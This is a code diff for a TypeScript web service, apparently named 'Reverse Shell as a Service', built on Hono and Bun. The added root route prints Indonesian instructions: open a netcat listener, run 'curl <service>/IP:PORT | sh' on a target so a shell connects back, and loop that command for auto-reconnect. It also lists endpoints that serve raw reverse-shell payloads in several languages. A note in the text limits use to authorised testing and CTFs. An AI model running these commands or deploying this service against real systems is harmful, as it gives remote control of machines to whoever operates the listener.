@@ -1,6 +1,5 @@
 import { Hono } from 'hono';
 import { payloads, render, byId, languages } from './payloads';
-import { renderUi } from './ui';
 
 const app = new Hono();
 
@@ -60,9 +59,36 @@ fi
 `;
 }
 
-// ── UI ────────────────────────────────────────────────────────────────────
+// ── Root: panduan 3 tahap (seperti repo asli) ─────────────────────────────
 app.get('/', (c) => {
-  return c.html(renderUi(payloads, languages(), DEFAULT_IP, DEFAULT_PORT));
+  return c.text(
+    `Reverse Shell as a Service (Hono + Bun edition)
+
+Hanya untuk penetration testing yang sah, CTF, dan edukasi keamanan
+pada sistem yang Anda miliki atau punya izin.
+
+  1. Buka listener di mesin Anda:
+
+     nc -l ${DEFAULT_PORT}
+
+  2. Di target (authorized), eksekusi output service ini:
+
+     curl ${new URL(c.req.url).origin}/${DEFAULT_IP}:${DEFAULT_PORT} | sh
+
+  3. Shell akan connect back ke listener Anda. Auto-reconnect:
+
+     while true; do curl <BASE_URL>/${DEFAULT_IP}:${DEFAULT_PORT} | sh; sleep 5; done
+
+Endpoint lain:
+  /payload/:id?ip=&port=   payload mentah satu bahasa (mis. /payload/python3-tcp)
+  /api/payloads?ip=&port=  semua payload dalam JSON
+  /health                  health check
+
+Payload tersedia dalam ${languages().length} bahasa: ${languages().join(', ')}
+`,
+    200,
+    { 'Content-Type': 'text/plain; charset=utf-8' },
+  );
 });
 
 // ── JSON API ──────────────────────────────────────────────────────────────
